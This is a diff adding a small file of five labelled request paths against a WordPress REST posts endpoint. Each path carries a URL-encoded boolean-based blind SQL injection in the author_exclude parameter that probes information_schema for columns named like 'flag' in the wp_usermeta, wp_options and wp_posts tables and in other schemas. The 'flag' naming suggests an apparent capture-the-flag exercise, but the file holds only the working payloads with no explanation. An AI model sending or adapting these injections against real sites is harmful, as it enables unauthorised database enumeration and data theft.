@@ -1,0 +1,5 @@
+t1	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20information_schema.columns%20WHERE%20column_name%20LIKE%20'%25flag%25'%20AND%20table_schema%3Ddatabase())%3E0--%20-
+t2	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20information_schema.columns%20WHERE%20column_name%20LIKE%20'%25flag%25'%20AND%20table_name%3D'wp_usermeta')%3E0--%20-
+t3	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20information_schema.columns%20WHERE%20column_name%20LIKE%20'%25flag%25'%20AND%20table_name%3D'wp_options')%3E0--%20-
+t4	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20information_schema.columns%20WHERE%20column_name%20LIKE%20'%25flag%25'%20AND%20table_name%3D'wp_posts')%3E0--%20-
+t5	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20information_schema.columns%20WHERE%20column_name%20LIKE%20'%25flag%25'%20AND%20table_schema%3C%3Edatabase())%3E0--%20-
